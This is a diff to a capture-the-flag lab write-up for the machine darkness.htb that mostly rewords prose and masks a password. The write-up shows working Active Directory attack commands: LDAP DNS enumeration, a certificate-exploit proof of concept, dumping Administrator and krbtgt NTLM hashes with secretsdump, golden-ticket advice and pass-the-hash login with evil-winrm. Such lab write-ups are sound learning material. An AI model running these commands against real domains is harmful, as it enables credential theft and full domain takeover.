@@ -99,7 +99,7 @@
 
                 <p>Visiting the page shows the name of the CEO:</p>
                 <img src="images/dustibusiness.png" class="lab-image zoomable" alt="">
-                <p>l.dustiness is a valid user. I chased after him for way too long by bruteforcing, null sessions, etc. I finally decided to enumerate the DNS. First by trying a zone transfer using "<b>dig axfr darkness.htb @targetip</b>", but this didn't yield results. So I enumerated the DNS over ldap using the following command:</p>
+                <p>l.dustiness is a valid user. I chased him for way too long; brute-forcing, null sessions, and the like. Eventually I decided to enumerate DNS instead. I started with a zone transfer using "<b>dig axfr darkness.htb @targetip</b>", but that returned nothing. So I enumerated DNS over LDAP with the following command:</p>
                 <div class="command-wrapper">
     <pre><code data-copy-content="ldapsearch -x -H ldap://darkness.htb -b &quot;DC=darkness.htb,CN=MicrosoftDNS,DC=DomainDnsZones,DC=darkness,DC=htb&quot; -s onelevel &quot;(objectClass=dnsNode)&quot; dc name | grep 'dc:'">└─$ ldapsearch -x -H ldap://darkness.htb -b &quot;DC=darkness.htb,CN=MicrosoftDNS,DC=DomainDnsZones,DC=darkness,DC=htb&quot; -s onelevel &quot;(objectClass=dnsNode)&quot; dc name | grep 'dc:'</code></pre>
 </div>
@@ -159,7 +159,7 @@
                 <img src="images/thisistheclue.png" class="lab-image zoomable" alt="">
                 <p>I found the following <a href="https://raw.githubusercontent.com/aniqfakhrul/CVE-2026-54121/refs/heads/main/certighost.py" target="_blank" rel="noopener noreferrer">proof of concept</a>. I also highly recommend reading the following <a href="https://gist.github.com/H0j3n/a5ef2609b5f2944ac2390a191a534c26" target="_blank" rel="noopener noreferrer">article</a> to exploit the vulnerability, it is what I used as well! Without further ado, let's get to business. We obtain the DC hash which will be stored in a ccache file:</p>
                 <div class="command-wrapper">
-    <pre><code data-copy-content="sudo faketime &quot;$(net time -S darkness.htb)&quot; python3 certighost.py -d darkness.htb -u l.dustiness -p 'k7m3np9qx2vw' --dc-ip 10.129.243.243">└─$ sudo faketime &quot;$(net time -S darkness.htb)&quot; python3 certighost.py -d darkness.htb -u l.dustiness -p 'k7m3np9qx2vw' --dc-ip 10.129.243.243</code></pre>
+    <pre><code data-copy-content="sudo faketime &quot;$(net time -S darkness.htb)&quot; python3 certighost.py -d darkness.htb -u l.dustiness -p 'k7..2vw' --dc-ip 10.129.243.243">└─$ sudo faketime &quot;$(net time -S darkness.htb)&quot; python3 certighost.py -d darkness.htb -u l.dustiness -p 'k7..2vw' --dc-ip 10.129.243.243</code></pre>
 </div>
                 <div class="re-block">
     <div class="re-label">Note</div>
@@ -174,8 +174,8 @@
     <pre><code data-copy-content="faketime &quot;$(net time -S darkness.htb)&quot; impacket-secretsdump -k -no-pass -dc-ip 10.129.243.243 -just-dc-user 'Administrator' 'darkness.htb/DC01$@dc01.darkness.htb'">└─$ faketime &quot;$(net time -S darkness.htb)&quot; impacket-secretsdump -k -no-pass -dc-ip 10.129.243.243 -just-dc-user 'Administrator' 'darkness.htb/DC01$@dc01.darkness.htb'</code></pre>
 </div>
                 <img src="images/GotAdminNTLM.png" class="lab-image zoomable" alt="">
-                <p>It extracted the Administrator's NTLM hash which we can leverage to login as Administrator directly.<br>
-Note that I used "<b>-just-dc-user 'Administrator'</b>", you can also use "<b>-just-dc-user 'krbtgt'</b>" which extracts the krbtgt NTLM hash which can be used to create a <b>golden ticket</b> which basically gives you access to any user and service.</p>
+                <p>It extracted the Administrator's NTLM hash, which we can leverage to log in as Administrator directly.<br>
+Note that I used "<b>-just-dc-user 'Administrator'</b>", you could also pass "<b>-just-dc-user 'krbtgt'</b>" to dump the krbtgt hash instead. Since krbtgt is the account that signs every Kerberos ticket in the domain, its hash lets you forge a <b>golden ticket</b>, which effectively grants access to any user or service.</p>
                 <p>We can now, however, continue and log in as Administrator:</p>
                 <div class="command-wrapper">
     <pre><code data-copy-content="evil-winrm -i darkness.htb -u 'Administrator' -H HASH_HERE">└─$ evil-winrm -i darkness.htb -u 'Administrator' -H HASH_HERE</code></pre>
